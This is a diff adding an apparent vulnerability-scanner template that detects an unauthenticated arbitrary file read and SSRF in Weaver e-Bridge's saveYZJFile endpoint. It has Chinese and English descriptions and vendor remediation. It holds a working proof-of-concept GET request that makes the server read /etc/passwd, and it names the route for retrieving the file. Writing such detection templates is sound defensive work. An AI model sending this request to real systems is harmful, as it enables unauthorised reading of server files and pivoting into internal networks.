@@ -1,0 +1,74 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-exp-weaver-ebridge-fileread
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/wxjsapi/saveYZJFile?fileName=ts7f3a9c2e8b1d4p6&downloadUrl=file:///etc/passwd&fileExt=txt'
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 未鉴权 saveYZJFile 接口按 downloadUrl 读取任意本地文件并返回含 id 的 JSON 元信息
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -100
+    Target: body
+    Condition: regex
+    Content: '"id"\s*:\s*"[0-9a-zA-Z-]{8,64}"'
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: 泛微e-Bridge
+Lang: [java]
+Tags: [file-read, ssrf]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 泛微云桥 e-Bridge saveYZJFile 未授权任意文件读取
+    Description: |
+      泛微云桥（e-Bridge）2018~2019 多个版本的 /wxjsapi/saveYZJFile 接口未做鉴权，且对
+      downloadUrl 参数支持的协议未做限制，攻击者可传入 file:/// 等地址让服务端读取任意
+      本地文件并保存，响应返回带 id 的文件元信息；随后可经 /file/fileNoLogin/<id> 取回
+      文件内容。该接口亦可作为 SSRF 跳板访问内网。
+      判定依据（响应结构特征）：仅当接口真实接受 file:// 下载请求时，响应 JSON 才包含
+      固定格式的 "id":"..." 文件标识字段；普通 404 / 登录页 / 错误页均不含该结构，
+      正则匹配误报率低。探测仅触发一次本地文件读取并落盘元信息，无命令执行。
+      已知边界：探测不执行第二步 /file/fileNoLogin/<id> 取回（id 动态生成），以响应结构
+      作为判定；个别版本 id 字段格式可能不同导致漏报，但不会误报。
+    Solution: |
+      升级泛微云桥至官方修复版本；对 /wxjsapi/saveYZJFile 接口增加鉴权，限制 downloadUrl
+      协议白名单（禁用 file://），关闭 /file/fileNoLogin 路由。
+  en:
+    Name: Weaver e-Bridge saveYZJFile Unauthenticated Arbitrary File Read
+    Description: |
+      Multiple Weaver e-Bridge builds (2018-2019) expose /wxjsapi/saveYZJFile without
+      authentication and accept arbitrary protocols in the downloadUrl parameter. An
+      attacker can supply file:/// URLs to make the server read arbitrary local files,
+      with the response returning file metadata including an id; the content is then
+      retrievable via /file/fileNoLogin/<id>. The endpoint also works as an SSRF pivot
+      into the internal network.
+      Detection (response structure): the JSON response contains a fixed
+      "id":"..." field only when the interface truly accepted the file:// download;
+      404 pages, login pages and error pages never contain it, so the regex match has low
+      false positives. The probe triggers one local file read only, no command execution.
+      Known limits: the fetch-back step is not performed (the id is dynamic); the decision
+      is based on the response structure. Some builds may use different id formats causing
+      misses, but not false positives.
+    Solution: |
+      Upgrade e-Bridge to the vendor-fixed version; add authentication to
+      /wxjsapi/saveYZJFile, whitelist downloadUrl protocols (disable file://), and remove
+      the /file/fileNoLogin route.
